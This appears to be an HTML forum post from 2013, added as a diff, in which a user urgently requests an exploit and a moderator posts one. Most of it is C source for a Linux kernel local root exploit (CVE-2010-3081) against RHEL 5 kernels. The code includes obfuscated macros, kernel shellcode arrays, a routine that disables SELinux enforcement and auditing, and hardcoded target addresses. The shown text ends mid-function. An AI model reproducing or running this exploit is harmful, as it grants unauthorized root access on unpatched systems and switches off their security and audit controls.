@@ -1,0 +1,1046 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>2.6.18-194.17.1.el5 x86_64 exp</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>2.6.18-194.17.1.el5 x86_64 exp</h1>
+
+<div class="meta">
+
+作者：xiaoxiaoabc
+
+<br>
+
+发布时间：2013-05-05 16:07:48
+
+<br>
+
+浏览：9123
+
+&nbsp;&nbsp;
+
+评论：38
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">2.6.18-194.17.1.el5 x86_64 exp</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-05-05 16:07:48</span>
+<span class="meta_comments"><a href="articles-22706.html#comments">38</a></span>
+                        <span class="meta_author"><a href="members-profile-5967.html" title="xiaoxiaoabc" rel="author" class="article-meta-data"><i class="fa fa-user"></i>xiaoxiaoabc</a></span>
+                        <span class="meta_eyes">9123</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">需要呢！！！急需。。。<img src="images/smilies/default/bq69.gif" smilieid="440" border="0" alt=""><br>
+<br>
+<br>
+----------------------------------------------------------------------------------------------<br>
+<br>
+版主附上三楼exp:<div id="code0"><pre><code class="c">====================================================<br>
+kernel-2.6.18.194 */*e15 */* 2010 Local Root Exploit<br>
+====================================================<br>
+# Author: Hackeri-AL<br>
+# Email : h-al [at] hotmail [dot] it<br>
+# Group : UAH / United ALBANIA Hackers<br>
+# Web&nbsp; &nbsp;: uah1.org.uk<br>
+# Greetz: LoocK3D - b4cKd00r ~<br>
+--------------------------------------------<br>
+/*<br>
+Diagnostic test for CVE-2010-3081 public exploit<br>
+Greg Price, Ksplice, Inc.<br>
+Tests whether the system has previously been exposed to the exploit<br>
+published as "hackerial.c" by Hackeri-AL on 2010 Sep 15.&nbsp;&nbsp;Based on the<br>
+original exploit code.<br>
+For more information, see<br>
+&nbsp;&nbsp;[url]http://www.ksplice.com/uptrack/cve-2010-3081[/url]<br>
+*/<br>
+<br>
+&nbsp; &nbsp;<br>
+#include &lt;poll.h&gt; <br>
+#include &lt;string.h&gt; <br>
+#include &lt;unistd.h&gt; <br>
+#include &lt;sys/types.h&gt; <br>
+#include &lt;stdlib.h&gt; <br>
+#include &lt;sys/wait.h&gt; <br>
+#include &lt;sys/utsname.h&gt; <br>
+#include &lt;sys/socket.h&gt; <br>
+#include &lt;sched.h&gt; <br>
+#include &lt;netinet/in.h&gt; <br>
+#include &lt;stdio.h&gt; <br>
+#include &lt;sys/stat.h&gt; <br>
+#include &lt;fcntl.h&gt; <br>
+#include &lt;sys/mman.h&gt; <br>
+#include &lt;sys/ipc.h&gt;&nbsp; &nbsp;<br>
+#include &lt;sys/msg.h&gt; <br>
+#include &lt;errno.h&gt; <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp;<br>
+#ifndef __i386__ <br>
+#error "r34d th3 c0d3 m0r0n!!# () #" <br>
+#else <br>
+#define _GNU_SOURCE <br>
+#define __dgdhdytrg55 unsigned int <br>
+#define __yyrhdgdtfs66ytgetrfd unsigned long long <br>
+#define __dhdyetgdfstreg__ memcpy <br>
+&nbsp; &nbsp;<br>
+#define VERT&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;"\033[32m" <br>
+#define NORM&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;"\033[0m" <br>
+#define BANNER&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; VERT"Ac1dB1tCh3z "NORM"VS Linux kernel 2.6 kernel 0d4y\n" <br>
+&nbsp; &nbsp;<br>
+#define KALLSYMS&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;"/proc/kallsyms" <br>
+#define TMAGIC_66TDFDRTS&nbsp; &nbsp;&nbsp; &nbsp;"/proc/timer_list" <br>
+#define SELINUX_PATH&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; "/selinux/enforce" <br>
+#define RW_FOPS&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;"timer_list_fops" <br>
+#define PER_C_DHHDYDGTREM7765 "per_cpu__current_task" <br>
+#define PREPARE_GGDTSGFSRFSD&nbsp;&nbsp;"prepare_creds" <br>
+#define OVERRIDE_GGDTSGFSRFSD "override_creds" <br>
+#define REVERT_DHDGTRRTEFDTD&nbsp;&nbsp;"revert_creds" <br>
+#define Y0Y0SMAP&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;0x100000UL <br>
+#define Y0Y0CMAP&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;0x200000UL <br>
+#define Y0Y0STOP&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;(Y0Y0SMAP+0xFFC) <br>
+#define J0J0S&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;0x00200000UL <br>
+#define J0J0R00T&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;0x002000F0UL <br>
+#define PAGE_SIZE&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; 0x1000 <br>
+&nbsp; &nbsp;<br>
+#define KERN_DHHDYTMLADSFPYT&nbsp; &nbsp;&nbsp;&nbsp;0x1 <br>
+#define KERN_DGGDYDTEGGETFDRLAK&nbsp;&nbsp;0x2 <br>
+#define KERN_HHSYPPLORQTWGFD&nbsp; &nbsp;&nbsp;&nbsp;0x4&nbsp; &nbsp;<br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp;<br>
+#define KERN_DIS_GGDYYTDFFACVFD_IDT&nbsp; &nbsp;&nbsp; &nbsp;0x8 <br>
+#define KERN_DIS_DGDGHHYTTFSR34353_FOPS&nbsp; &nbsp;&nbsp;&nbsp;0x10 <br>
+#define KERN_DIS_GGDHHDYQEEWR4432PPOI_LSM&nbsp; &nbsp;&nbsp; &nbsp;0x20 <br>
+&nbsp; &nbsp;<br>
+#define KERN_DIS_GGSTEYGDTREFRET_SEL1NUX&nbsp;&nbsp;0x40 <br>
+&nbsp; &nbsp;<br>
+#define isRHHGDPPLADSF(ver) (strstr(ver, ".el4") || strstr(ver,".el5")) <br>
+&nbsp; &nbsp;<br>
+#define TRY_REMAP_DEFAULT 1 <br>
+&nbsp; &nbsp;<br>
+#define __gggdfstsgdt_dddex(f, a...) do { fprintf(stdout, f, ## a); } while(0) <br>
+#define __pppp_tegddewyfg(s) do { fprintf(stdout, "%s", s); } while(0) <br>
+#define __xxxfdgftr_hshsgdt(s) do { perror(s); exit(-1); } while(0) <br>
+#define __yyy_tegdtfsrer(s) do { fprintf(stderr, s); exit(-1); } while(0) <br>
+&nbsp; &nbsp;<br>
+static char buffer[1024]; <br>
+static int s; <br>
+static int flags=0; <br>
+volatile static socklen_t magiclen=0; <br>
+static int useidt=0, usefops=0, uselsm=0; <br>
+static __yyrhdgdtfs66ytgetrfd _m_fops=0,_m_cred[3] = {0,0,0}; <br>
+static __dgdhdytrg55 _m_cpu_off=0; <br>
+static char krelease[64]; <br>
+static char kversion[128]; <br>
+&nbsp; &nbsp;<br>
+#define R0C_0FF 14 <br>
+static char ttrg0ccc[]= <br>
+"\x51\x57\x53\x56\x48\x31\xc9\x48\x89\xf8\x48\x31\xf6\xbe\x41\x41\x41\x41"&nbsp; &nbsp;<br>
+"\x3b\x30\x75\x1f\x3b\x70\x04\x75\x1a\x3b\x70\x08\x75\x15\x3b\x70\x0c"&nbsp; &nbsp;<br>
+"\x75\x10\x48\x31\xdb\x89\x18\x89\x58\x04\x89\x58\x08\x89\x58\x0c\xeb\x11"&nbsp; &nbsp;&nbsp;&nbsp;<br>
+"\x48\xff\xc0\x48\xff\xc1\x48\x81\xf9\x4c\x04\x00\x00\x74\x02"&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; <br>
+"\xeb\xcc\x5e\x5b\x5f\x59\xc3";&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;<br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp;<br>
+#define R0YTTTTUHLFSTT_OFF1 5 <br>
+#define R0YGGSFDARTDF_DHDYTEGRDFD_D 21 <br>
+#define R0TDGFSRSLLSJ_SHSYSTGD 45 <br>
+char r1ngrrrrrrr[]= <br>
+"\x53\x52\x57\x48\xbb\x41\x41\x41\x41\x41\x41\x41\x41\xff\xd3"&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;<br>
+"\x50\x48\x89\xc7\x48\xbb\x42\x42\x42\x42\x42\x42\x42\x42"&nbsp; &nbsp;<br>
+"\xff\xd3\x48\x31\xd2\x89\x50\x04\x89\x50\x14\x48\x89\xc7"&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; <br>
+"\x48\xbb\x43\x43\x43\x43\x43\x43\x43\x43"&nbsp; &nbsp;<br>
+"\xff\xd3\x5f\x5f\x5a\x5b\xc3";&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;<br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp;<br>
+#define RJMPDDTGR_OFF 13 <br>
+#define RJMPDDTGR_DHDYTGSCAVSF 7 <br>
+#define RJMPDDTGR_GDTDGTSFRDFT 25 <br>
+static char ttrfd0[]= <br>
+"\x57\x50\x65\x48\x8b\x3c\x25\x00\x00\x00\x00"<br>
+"\x48\xb8\x41\x41\x41\x41\x41\x41\x41\x41\xff\xd0"&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;<br>
+"\x58\x5f"<br>
+"\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90"<br>
+"\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90"<br>
+"\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90"<br>
+"\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90"<br>
+"\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90"<br>
+"\xc3"; <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp;<br>
+/* implement selinux bypass for IDT ! */<br>
+#define RJMPDDTGR_OFF_IDT 14 <br>
+#define RJMPDDTGR_DYHHTSFDARE 8 <br>
+#define RJMPDDTGR_DHDYSGTSFDRTAC_SE 27 <br>
+static char ruujhdbgatrfe345[]= <br>
+"\x0f\x01\xf8\x65\x48\x8b\x3c\x25\x00\x00\x00\x00"&nbsp; &nbsp;&nbsp; &nbsp; <br>
+"\x48\xb8\x41\x41\x41\x41\x41\x41\x41\x41\xff\xd0"&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;<br>
+"\x0f\x01\xf8"<br>
+"\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90"<br>
+"\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90"<br>
+"\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90"<br>
+"\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90"<br>
+"\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90"<br>
+"\x48\xcf";&nbsp; &nbsp;<br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp;<br>
+#define CJE_4554TFFDTRMAJHD_OFF&nbsp;&nbsp;10 <br>
+#define RJMPDDTGR_AYYYDGTREFCCV7761_OF&nbsp; &nbsp;&nbsp; &nbsp;23 <br>
+static char dis4blens4sel1nuxhayettgdr64545[]= <br>
+"\x41\x52\x50"<br>
+"\xb8\x00\x00\x00\x00"<br>
+"\x49\xba\x41\x41\x41\x41\x41\x41\x41\x41"<br>
+"\x41\x89\x02"<br>
+"\x49\xba\x42\x42\x42\x42\x42\x42\x42\x42"<br>
+"\x41\x89\x02"<br>
+"\x58\x41\x5a";&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp;<br>
+/* rhel LSM stuffs */<br>
+#define RHEL_LSM_OFF 98 <br>
+&nbsp; &nbsp;<br>
+struct LSM_rhel&nbsp; &nbsp;<br>
+{&nbsp; &nbsp;<br>
+&nbsp;&nbsp;__yyrhdgdtfs66ytgetrfd selinux_ops; <br>
+&nbsp;&nbsp;__yyrhdgdtfs66ytgetrfd capability_ops; <br>
+&nbsp;&nbsp;__yyrhdgdtfs66ytgetrfd dummy_security_ops; <br>
+&nbsp; &nbsp;<br>
+&nbsp;&nbsp;__yyrhdgdtfs66ytgetrfd selinux_enforcing; <br>
+&nbsp;&nbsp;__yyrhdgdtfs66ytgetrfd audit_enabled; <br>
+&nbsp; &nbsp;<br>
+&nbsp;&nbsp;const char *krelease;&nbsp; &nbsp;<br>
+&nbsp;&nbsp;const char *kversion; <br>
+&nbsp; &nbsp;<br>
+}; <br>
+&nbsp; &nbsp;<br>
+struct LSM_rhel known_targets[4]= <br>
+{ <br>
+&nbsp;&nbsp;{ <br>
+&nbsp; &nbsp; 0xffffffff8031e600ULL, <br>
+&nbsp; &nbsp; 0xffffffff8031fec0ULL, <br>
+&nbsp; &nbsp; 0xffffffff804acc00ULL, <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp; 0xffffffff804af960ULL, <br>
+&nbsp; &nbsp; 0xffffffff8049b124ULL, <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp; "2.6.18-164.el5", <br>
+&nbsp; &nbsp; "#1 SMP Thu Sep 3 03:28:30 EDT 2009"&nbsp;&nbsp;// to manage minor/bug fix changes <br>
+&nbsp;&nbsp;}, <br>
+&nbsp;&nbsp;{ <br>
+&nbsp; &nbsp;0xffffffff8031f600ULL, <br>
+&nbsp; &nbsp;0xffffffff80320ec0ULL, <br>
+&nbsp; &nbsp;0xffffffff804afc00ULL, <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp;0xffffffff804b2960ULL, <br>
+&nbsp; &nbsp;0xffffffff8049e124ULL, <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp;"2.6.18-164.11.1.el5", <br>
+&nbsp; &nbsp;"#1 SMP Wed Jan 6 13:26:04 EST 2010"<br>
+&nbsp;&nbsp;}, <br>
+&nbsp;&nbsp;{ <br>
+&nbsp; &nbsp; 0xffffffff805296a0ULL, <br>
+&nbsp; &nbsp; 0xffffffff8052af60ULL, <br>
+&nbsp; &nbsp; 0xffffffff806db1e0ULL, <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp; 0xffffffff806ddf40ULL, <br>
+&nbsp; &nbsp; 0xffffffff806d5324ULL, <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp; "2.6.18-164.11.1.el5xen", <br>
+&nbsp; &nbsp; "#1 SMP Wed Jan 20 08:06:04 EST 2010"&nbsp; &nbsp;// default xen <br>
+&nbsp;&nbsp;}, <br>
+&nbsp;&nbsp;{ <br>
+&nbsp; &nbsp; 0xffffffff8031f600ULL,// d selinux_ops <br>
+&nbsp; &nbsp; 0xffffffff80320ec0ULL,// d capability_ops <br>
+&nbsp; &nbsp; 0xffffffff804afc00ULL,// B dummy_security_ops <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp; 0xffffffff804b2960ULL,// B selinux_enforcing <br>
+&nbsp; &nbsp; 0xffffffff8049e124ULL,// B audit_enabled <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp; "2.6.18-164.11.1.el5", <br>
+&nbsp; &nbsp; "#1 SMP Wed Jan 20 07:32:21 EST 2010" // tripwire target LoL <br>
+&nbsp; &nbsp;} <br>
+&nbsp; &nbsp;<br>
+}; <br>
+&nbsp; &nbsp;<br>
+static struct LSM_rhel *curr_target=NULL, dyn4nt4n1labeggeyrthryt; <br>
+&nbsp; &nbsp;<br>
+struct socketcallAT <br>
+{ <br>
+&nbsp;&nbsp;int s; <br>
+&nbsp;&nbsp;int level; <br>
+&nbsp;&nbsp;int optname; <br>
+&nbsp;&nbsp;void *optval; <br>
+&nbsp;&nbsp;volatile socklen_t *optlen;&nbsp; &nbsp;<br>
+}__attribute__((packed)); <br>
+&nbsp; &nbsp;<br>
+struct idt64from32_s&nbsp; &nbsp;<br>
+{ <br>
+&nbsp;&nbsp;unsigned short limit; <br>
+&nbsp;&nbsp;unsigned long base; <br>
+}__attribute__((packed)); <br>
+&nbsp; &nbsp;<br>
+static __yyrhdgdtfs66ytgetrfd getidt() <br>
+{ <br>
+&nbsp;&nbsp;struct idt64from32_s idt; <br>
+&nbsp;&nbsp;memset(&amp;idt, 0x00, sizeof(struct idt64from32_s)); <br>
+&nbsp;&nbsp;asm volatile("sidt %0" : "=m"(idt)); <br>
+&nbsp;&nbsp;return idt.base | 0xFFFFFFFF00000000ULL; <br>
+} <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp;<br>
+static int isSelinuxEnabled() <br>
+{ <br>
+&nbsp;&nbsp;FILE *selinux_f; <br>
+&nbsp;&nbsp;selinux_f = fopen(SELINUX_PATH, "r"); <br>
+&nbsp;&nbsp;if(selinux_f == NULL) <br>
+&nbsp;&nbsp;{ <br>
+&nbsp; &nbsp; if(errno == EPERM) <br>
+&nbsp; &nbsp;&nbsp; &nbsp;return 1; <br>
+&nbsp; &nbsp; else <br>
+&nbsp; &nbsp;&nbsp;&nbsp;return 0; <br>
+&nbsp;&nbsp;} <br>
+&nbsp; &nbsp;<br>
+&nbsp;&nbsp;fclose(selinux_f); <br>
+&nbsp;&nbsp;return 1; <br>
+} <br>
+&nbsp; &nbsp;<br>
+static int wtfyourunhere_heee(char *out_release, char* out_version) <br>
+{ <br>
+int ret; const char*ptr; <br>
+int count=0; <br>
+char r[32], *bptr; <br>
+struct utsname buf; <br>
+ret =&nbsp;&nbsp;uname(&amp;buf); <br>
+&nbsp; &nbsp;<br>
+if(ret &lt; 0) <br>
+&nbsp; &nbsp;return -1;&nbsp; &nbsp;<br>
+&nbsp; &nbsp;<br>
+strcpy(out_release, buf.release); <br>
+strcpy(out_version, buf.version); <br>
+&nbsp; &nbsp;<br>
+ptr = buf.release; <br>
+bptr = r; <br>
+memset(r, 0x00, sizeof(r));&nbsp; &nbsp;<br>
+while(*ptr) <br>
+{ <br>
+&nbsp; &nbsp;if(count == 2) <br>
+&nbsp; &nbsp; { <br>
+&nbsp; &nbsp;&nbsp; &nbsp;if(*ptr &gt;= '0' &amp;&amp; *ptr &lt;= '9') <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;*bptr++ = *ptr; <br>
+&nbsp; &nbsp;&nbsp; &nbsp;else<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;break; <br>
+&nbsp; &nbsp; } <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp;if(*ptr == '.') <br>
+&nbsp; &nbsp;&nbsp;&nbsp;count++; <br>
+&nbsp; &nbsp;ptr++; <br>
+} <br>
+&nbsp; &nbsp;<br>
+if(strlen(r) &lt; 1 || !atoi(r)) <br>
+&nbsp; &nbsp;return -1;&nbsp; &nbsp;<br>
+&nbsp; &nbsp;<br>
+return atoi(r);&nbsp; &nbsp;<br>
+} <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp;<br>
+static void p4tch_sel1nux_codztegfaddczda(struct LSM_rhel *table) <br>
+{ <br>
+&nbsp;&nbsp;*((__yyrhdgdtfs66ytgetrfd *)(dis4blens4sel1nuxhayettgdr64545 + CJE_4554TFFDTRMAJHD_OFF)) = table-&gt;selinux_enforcing; <br>
+&nbsp;&nbsp;*((__yyrhdgdtfs66ytgetrfd *)(dis4blens4sel1nuxhayettgdr64545 + RJMPDDTGR_AYYYDGTREFCCV7761_OF)) = table-&gt;audit_enabled; <br>
+&nbsp;&nbsp;__dhdyetgdfstreg__(ttrfd0 + RJMPDDTGR_GDTDGTSFRDFT, dis4blens4sel1nuxhayettgdr64545, sizeof(dis4blens4sel1nuxhayettgdr64545)-1);&nbsp; &nbsp;<br>
+&nbsp;&nbsp;__dhdyetgdfstreg__(ruujhdbgatrfe345 + RJMPDDTGR_DHDYSGTSFDRTAC_SE, dis4blens4sel1nuxhayettgdr64545, sizeof(dis4blens4sel1nuxhayettgdr64545)-1);&nbsp; &nbsp;<br>
+} <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp;<br>
+static __yyrhdgdtfs66ytgetrfd get_sym_ex(const char* s, const char* filename, int ignore_flag) <br>
+{ <br>
+&nbsp;&nbsp;FILE *ka; <br>
+&nbsp;&nbsp;char line[512]; <br>
+&nbsp;&nbsp;char reloc_a[64]; <br>
+&nbsp;&nbsp;char reloc[64]; <br>
+&nbsp; &nbsp;<br>
+&nbsp;&nbsp;if(!(flags &amp; KERN_HHSYPPLORQTWGFD) &amp;&amp; !ignore_flag) <br>
+&nbsp; &nbsp; return 0; <br>
+&nbsp; &nbsp;&nbsp;&nbsp;<br>
+&nbsp;&nbsp;ka = fopen(filename, "r"); <br>
+&nbsp;&nbsp;if(!ka) <br>
+&nbsp; &nbsp; return 0; <br>
+&nbsp; &nbsp;<br>
+&nbsp;&nbsp;while(fgets(line, 512, ka) != NULL) <br>
+&nbsp;&nbsp;{ <br>
+&nbsp; &nbsp; char *l_p&nbsp;&nbsp;= line; <br>
+&nbsp; &nbsp; char *ra_p = reloc_a; <br>
+&nbsp; &nbsp; char *r_p&nbsp; &nbsp; = reloc; <br>
+&nbsp; &nbsp; memset(reloc, 0x00, sizeof(reloc)); <br>
+&nbsp; &nbsp; memset(reloc_a, 0x00, sizeof(reloc_a)); <br>
+&nbsp; &nbsp; while(*l_p != ' ' &amp;&amp; (ra_p - reloc_a)&nbsp;&nbsp;&lt; 64) <br>
+&nbsp; &nbsp;&nbsp; &nbsp;*ra_p++ = *l_p++;&nbsp; &nbsp;<br>
+&nbsp; &nbsp; l_p += 3; <br>
+&nbsp; &nbsp; while(*l_p != ' ' &amp;&amp; *l_p != '\n' &amp;&amp; *l_p != '\t' &amp;&amp; (r_p - reloc) &lt; 64) <br>
+&nbsp; &nbsp;&nbsp; &nbsp;*r_p++ = *l_p++; <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp; if(!strcmp(reloc, s)) <br>
+&nbsp; &nbsp; { <br>
+&nbsp; &nbsp;&nbsp; &nbsp;__gggdfstsgdt_dddex("$$$ %s-&gt;%s\n", s, reloc_a); <br>
+&nbsp; &nbsp;&nbsp; &nbsp;return strtoull(reloc_a, NULL, 16);&nbsp; &nbsp;<br>
+&nbsp; &nbsp; } <br>
+&nbsp;&nbsp;} <br>
+&nbsp; &nbsp;<br>
+&nbsp;&nbsp;return 0;&nbsp; &nbsp;<br>
+} <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp;<br>
+static inline __yyrhdgdtfs66ytgetrfd get_sym(const char* s) <br>
+{ <br>
+&nbsp;&nbsp;return get_sym_ex(s, KALLSYMS, 0); <br>
+} <br>
+&nbsp; &nbsp;<br>
+static int parse_cred(const char* val) <br>
+{ <br>
+&nbsp;&nbsp;int i=0; <br>
+&nbsp;&nbsp;const char* p = val; <br>
+&nbsp;&nbsp;char local[64], *l; <br>
+&nbsp;&nbsp;for(i=0; i&lt;3; i++)&nbsp; &nbsp;<br>
+&nbsp;&nbsp;{ <br>
+&nbsp; &nbsp; memset(local, 0x00, sizeof(local)); <br>
+&nbsp; &nbsp; l = local; <br>
+&nbsp; &nbsp; while(*p &amp;&amp; *p != ',') <br>
+&nbsp; &nbsp;&nbsp; &nbsp;*l++ = *p++; <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp; if(!(*p) &amp;&amp; i != 2) <br>
+&nbsp; &nbsp;&nbsp; &nbsp;return -1; <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp; _m_cred[i] = strtoull(local, NULL, 16); <br>
+&nbsp; &nbsp; p++; <br>
+&nbsp;&nbsp;} <br>
+&nbsp; &nbsp;<br>
+&nbsp;&nbsp;return 0;&nbsp; &nbsp;<br>
+} <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp;<br>
+#define SELINUX_OPS&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;"selinux_ops" <br>
+#define DUMMY_SECURITY_OPS "dummy_security_ops" <br>
+#define CAPABILITY_OPS&nbsp; &nbsp;&nbsp;&nbsp;"capability_ops" <br>
+#define SELINUX_ENFORCING&nbsp;&nbsp;"selinux_enforcing" <br>
+#define AUDIT_ENABLED&nbsp; &nbsp;&nbsp; &nbsp;"audit_enabled" <br>
+&nbsp; &nbsp;<br>
+struct LSM_rhel *lsm_rhel_find_target(int check_rhel) <br>
+{ <br>
+&nbsp; &nbsp;int i; <br>
+&nbsp; &nbsp;char mapbuf[128]; <br>
+&nbsp; &nbsp;struct LSM_rhel *lsm = &amp;(known_targets[0]); <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp;if(check_rhel &amp;&amp; !isRHHGDPPLADSF(krelease)) <br>
+&nbsp; &nbsp;{ <br>
+&nbsp; &nbsp;&nbsp;&nbsp;__pppp_tegddewyfg("!!! N0t a RH3l k3rn3l \n"); <br>
+&nbsp; &nbsp;&nbsp;&nbsp;return NULL; <br>
+&nbsp; &nbsp;} <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp;__pppp_tegddewyfg("$$$ L00k1ng f0r kn0wn t4rg3tz.. \n"); <br>
+&nbsp; &nbsp;for(i=0; i&lt;sizeof(known_targets)/sizeof(struct LSM_rhel); i++, lsm++) <br>
+&nbsp; &nbsp;{ <br>
+&nbsp; &nbsp;&nbsp;&nbsp;if(!strcmp(krelease, lsm-&gt;krelease) &amp;&amp; !strcmp(kversion, lsm-&gt;kversion)) <br>
+&nbsp; &nbsp;&nbsp;&nbsp;{ <br>
+&nbsp; &nbsp;&nbsp; &nbsp; __gggdfstsgdt_dddex("$$$ Th1z b1tch 1z t0azt. kn0wn t4rg3t: %s %s \n", lsm-&gt;krelease, lsm-&gt;kversion); <br>
+&nbsp; &nbsp;&nbsp; &nbsp; return lsm; <br>
+&nbsp; &nbsp;&nbsp;&nbsp;} <br>
+&nbsp; &nbsp;} <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp;__pppp_tegddewyfg("$$$ c0mput3r 1z aqu1r1ng n3w t4rg3t...\n"); <br>
+&nbsp; &nbsp;strcpy(mapbuf, "/boot/System.map-"); <br>
+&nbsp; &nbsp;strcat(mapbuf, krelease); <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp;dyn4nt4n1labeggeyrthryt.selinux_ops&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;= get_sym_ex(SELINUX_OPS, mapbuf, 1); <br>
+&nbsp; &nbsp;dyn4nt4n1labeggeyrthryt.dummy_security_ops = get_sym_ex(DUMMY_SECURITY_OPS, mapbuf, 1); <br>
+&nbsp; &nbsp;dyn4nt4n1labeggeyrthryt.capability_ops&nbsp; &nbsp;&nbsp;&nbsp;= get_sym_ex(CAPABILITY_OPS, mapbuf, 1); <br>
+&nbsp; &nbsp;dyn4nt4n1labeggeyrthryt.selinux_enforcing&nbsp;&nbsp;= get_sym_ex(SELINUX_ENFORCING, mapbuf, 1); <br>
+&nbsp; &nbsp;dyn4nt4n1labeggeyrthryt.audit_enabled&nbsp; &nbsp;&nbsp; &nbsp;= get_sym_ex(AUDIT_ENABLED, mapbuf, 1); <br>
+&nbsp; &nbsp;<br>
